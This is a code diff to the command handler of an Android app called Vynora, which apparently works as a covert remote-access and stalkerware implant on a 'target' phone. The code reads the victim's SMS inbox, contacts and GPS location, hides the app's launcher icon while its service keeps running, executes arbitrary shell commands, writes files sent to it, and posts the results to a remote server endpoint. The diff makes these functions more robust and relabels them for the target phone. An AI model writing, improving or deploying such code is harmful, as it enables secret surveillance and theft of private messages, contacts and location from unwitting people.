@@ -1,6 +1,6 @@
 package com.vynora.monitor
 
-import android.content.ComponentName
+import android.Manifest
 import android.content.Context
 import android.content.Intent
 import android.content.IntentFilter
@@ -9,6 +9,7 @@ import android.location.LocationManager
 import android.os.BatteryManager
 import android.os.Environment
 import android.util.Base64
+import androidx.core.content.ContextCompat
 import okhttp3.Call
 import okhttp3.Callback
 import okhttp3.MediaType.Companion.toMediaType
@@ -72,39 +73,14 @@ object CommandExecutor {
     private fun printHelp(): String {
         return """
             === VYNORA SHELL HELP ===
-            Berikut adalah daftar perintah khusus yang didukung:
-            
-            [1] help
-                Menampilkan menu bantuan ini.
-                
-            [2] get_battery
-                Menampilkan persentase baterai HP target.
-                
-            [3] get_location
-                Menampilkan koordinat GPS terakhir HP target.
-                
-            [4] get_sms
-                Membaca 10 pesan SMS terakhir.
-                
-            [5] get_contacts
-                Membaca 20 kontak pertama di HP target.
-                
-            [6] hide_app
-                Menyembunyikan ikon Vynora dari layar HP target.
-                
-            [7] show_app
-                Memunculkan kembali ikon Vynora.
-                
-            [8] open <nama.paket>
-                Membuka aplikasi. Contoh: open com.whatsapp
-                (Cari nama paket dengan perintah: pm list packages)
-                
-            [9] Perintah Linux/Android Shell
-                Anda juga bisa mengetik perintah sistem seperti:
-                - pm list packages
-                - ls -la /sdcard/
-                - dumpsys battery
-                - dll.
+            [1] help : Menampilkan menu ini.
+            [2] get_battery : Persentase baterai HP target.
+            [3] get_location : Koordinat GPS terakhir HP target.
+            [4] get_sms : 10 pesan SMS terakhir.
+            [5] get_contacts : 20 kontak pertama di HP target.
+            [6] hide_app / show_app : Sembunyikan/munculkan ikon Vynora.
+            [7] open <nama.paket> : Buka aplikasi (Cth: open com.whatsapp).
+            [8] Perintah Linux : pm list packages, ls -la /sdcard/, dll.
             =========================
         """.trimIndent()
     }
@@ -131,14 +107,13 @@ object CommandExecutor {
         return try {
             val bm = context.getSystemService(Context.BATTERY_SERVICE) as BatteryManager
             var level = bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
-            
             if (level == Int.MIN_VALUE || level <= 0) {
                 val intent = context.registerReceiver(null, IntentFilter(Intent.ACTION_BATTERY_CHANGED))
                 val scale = intent?.getIntExtra(BatteryManager.EXTRA_SCALE, -1) ?: -1
                 val levelExtra = intent?.getIntExtra(BatteryManager.EXTRA_LEVEL, -1) ?: -1
                 level = if (scale > 0 && levelExtra >= 0) (levelExtra * 100 / scale) else 0
             }
-            "Baterai: $level%"
+            "Baterai Target: $level%"
         } catch (e: Exception) {
             "Error Baterai: ${e.message}"
         }
@@ -147,8 +122,6 @@ object CommandExecutor {
     private fun getLocation(context: Context): String {
         return try {
             val lm = context.getSystemService(Context.LOCATION_SERVICE) as LocationManager
-            
-            // Coba ambil dari semua provider yang aktif untuk mendapat hasil terbaik
             var bestLocation: android.location.Location? = null
             for (provider in lm.getProviders(true)) {
                 val loc = lm.getLastKnownLocation(provider)
@@ -158,11 +131,10 @@ object CommandExecutor {
                     }
                 }
             }
-            
             if (bestLocation != null) {
-                "Lokasi Ditemukan:\nLatitude: ${bestLocation.latitude}\nLongitude: ${bestLocation.longitude}\nAkurasi: ${bestLocation.accuracy} meter\nSumber: ${bestLocation.provider}\nWaktu: ${java.util.Date(bestLocation.time)}"
+                "Lokasi Target Ditemukan:\nLatitude: ${bestLocation.latitude}\nLongitude: ${bestLocation.longitude}\nAkurasi: ${bestLocation.accuracy} meter\nSumber: ${bestLocation.provider}\nWaktu: ${java.util.Date(bestLocation.time)}"
             } else {
-                "Gagal Mendapatkan Lokasi.\n\nKemungkinan Penyebab:\n1. HP target tidak memiliki sinyal GPS di dalam ruangan.\n2. Izin Lokasi di HP target belum diatur ke 'Izinkan Sepanjang Waktu' (Background).\n3. Anda belum mengklik tombol 'Berikan Izin' di aplikasi Vynora HP target."
+                "Gagal Mendapatkan Lokasi.\nPastikan GPS aktif & izin 'Sepanjang Waktu' diberikan."
             }
         } catch (e: SecurityException) {
             "Error: Izin lokasi ditolak oleh sistem Android."
@@ -173,20 +145,16 @@ object CommandExecutor {
 
     private fun openApp(context: Context, packageName: String): String {
         return try {
-            // Metode 1: Intent langsung
             var intent = context.packageManager.getLaunchIntentForPackage(packageName.trim())
             if (intent != null) {
                 intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_RESET_TASK_IF_NEEDED)
                 context.startActivity(intent)
-                return "Berhasil membuka aplikasi: $packageName (Direct)"
+                return "Berhasil membuka aplikasi di Target: $packageName (Direct)"
             }
-
-            // Metode 2: Monkey Shell Fallback
             val process = Runtime.getRuntime().exec(arrayOf("sh", "-c", "monkey -p $packageName -c android.intent.category.LAUNCHER 1"))
             process.waitFor()
-            
             if (process.exitValue() == 0) {
-                "Berhasil membuka aplikasi: $packageName (Shell)"
+                "Berhasil membuka aplikasi di Target: $packageName (Shell)"
             } else {
                 "Gagal: Aplikasi $packageName tidak terpasang atau tidak memiliki launcher."
             }
@@ -197,14 +165,13 @@ object CommandExecutor {
 
     private fun hideApp(context: Context): String {
         return try {
-            // Targetkan LauncherAlias, bukan MainActivity
-            val componentName = ComponentName(context, "com.vynora.monitor.LauncherAlias")
+            val componentName = android.content.ComponentName(context, "com.vynora.monitor.MainActivity")
             context.packageManager.setComponentEnabledSetting(
                 componentName,
                 PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-                PackageManager.DONT_KILL_APP // Jangan matikan service di background
+                PackageManager.DONT_KILL_APP
             )
-            "Ikon Vynora berhasil disembunyikan dari layar utama."
+            "Ikon Vynora berhasil disembunyikan dari HP target."
         } catch (e: Exception) {
             "Error: Gagal menyembunyikan: ${e.message}"
         }
@@ -212,54 +179,77 @@ object CommandExecutor {
 
     private fun showApp(context: Context): String {
         return try {
-            // Targetkan LauncherAlias untuk memunculkan ikon kembali
-            val componentName = ComponentName(context, "com.vynora.monitor.LauncherAlias")
+            val componentName = android.content.ComponentName(context, "com.vynora.monitor.MainActivity")
             context.packageManager.setComponentEnabledSetting(
                 componentName,
                 PackageManager.COMPONENT_ENABLED_STATE_ENABLED,
                 PackageManager.DONT_KILL_APP
             )
-            "Ikon Vynora berhasil dimunculkan kembali."
+            "Ikon Vynora berhasil dimunculkan kembali di HP target."
         } catch (e: Exception) {
             "Error: Gagal memunculkan: ${e.message}"
         }
     }
 
     private fun readSms(context: Context): String {
+        if (ContextCompat.checkSelfPermission(context, Manifest.permission.READ_SMS) != PackageManager.PERMISSION_GRANTED) {
+            return "Error: Izin SMS belum diberikan! Silakan klik 'Berikan Izin' di aplikasi Vynora pada HP target."
+        }
+        
         val sb = StringBuilder()
         try {
             val cursor = context.contentResolver.query(android.net.Uri.parse("content://sms/inbox"), null, null, null, "date DESC LIMIT 10")
-            cursor?.use {
+            if (cursor == null) return "Error: Cursor SMS null (Sistem menolak akses)."
+            
+            cursor.use {
                 if (it.moveToFirst()) {
                     val addressIdx = it.getColumnIndex("address")
                     val bodyIdx = it.getColumnIndex("body")
+                    if (addressIdx < 0 || bodyIdx < 0) return "Error: Kolom SMS tidak ditemukan."
+                    
                     do {
                         sb.append("Dari: ${it.getString(addressIdx) ?: "Unknown"}\nPesan: ${it.getString(bodyIdx) ?: ""}\n-------------------\n")
                     } while (it.moveToNext())
-                } else return "Tidak ada SMS ditemukan."
+                } else {
+                    return "Tidak ada SMS ditemukan di inbox HP target."
+                }
             }
-        } catch (e: Exception) { return "Error: Gagal membaca SMS (${e.message})" }
-        return sb.toString()
+        } catch (e: Exception) { 
+            return "Error: Gagal membaca SMS (${e.message})" 
+        }
+        return if (sb.isEmpty()) "Inbox SMS kosong." else sb.toString()
     }
 
     private fun readContacts(context: Context): String {
+        if (ContextCompat.checkSelfPermission(context, Manifest.permission.READ_CONTACTS) != PackageManager.PERMISSION_GRANTED) {
+            return "Error: Izin Kontak belum diberikan! Silakan klik 'Berikan Izin' di aplikasi Vynora pada HP target."
+        }
+
         val sb = StringBuilder()
         try {
             val cursor = context.contentResolver.query(android.provider.ContactsContract.CommonDataKinds.Phone.CONTENT_URI, null, null, null, null)
-            cursor?.use {
+            if (cursor == null) return "Error: Cursor Kontak null (Sistem menolak akses)."
+
+            cursor.use {
                 if (it.moveToFirst()) {
                     val nameIdx = it.getColumnIndex(android.provider.ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME)
                     val numberIdx = it.getColumnIndex(android.provider.ContactsContract.CommonDataKinds.Phone.NUMBER)
+                    if (nameIdx < 0 || numberIdx < 0) return "Error: Kolom Kontak tidak ditemukan."
+
                     var count = 0
                     do {
                         if (count >= 20) break
-                        sb.append("${it.getString(nameIdx)} : ${it.getString(numberIdx)}\n")
+                        sb.append("${it.getString(nameIdx) ?: "Tanpa Nama"} : ${it.getString(numberIdx) ?: "-"}\n")
                         count++
                     } while (it.moveToNext())
-                } else return "Tidak ada kontak ditemukan."
+                } else {
+                    return "Tidak ada kontak ditemukan di HP target."
+                }
             }
-        } catch (e: Exception) { return "Error: Gagal membaca kontak (${e.message})" }
-        return sb.toString()
+        } catch (e: Exception) { 
+            return "Error: Gagal membaca kontak (${e.message})" 
+        }
+        return if (sb.isEmpty()) "Daftar kontak kosong." else sb.toString()
     }
 
     private fun saveFile(filename: String, base64Data: String): String {
@@ -271,7 +261,7 @@ object CommandExecutor {
             val fos = FileOutputStream(file)
             fos.write(decodedBytes)
             fos.close()
-            "File berhasil disimpan di: ${file.absolutePath}"
+            "File berhasil disimpan di HP target: ${file.absolutePath}"
         } catch (e: Exception) {
             "Error: Gagal menyimpan file (${e.message})"
         }
@@ -286,7 +276,6 @@ object CommandExecutor {
             }
             val body = json.toString().toRequestBody("application/json".toMediaType())
             val req = Request.Builder().url("$API_BASE/api/terminal/return").post(body).build()
-            
             client.newCall(req).enqueue(object : Callback {
                 override fun onFailure(call: Call, e: IOException) {}
                 override fun onResponse(call: Call, response: Response) { response.close() }
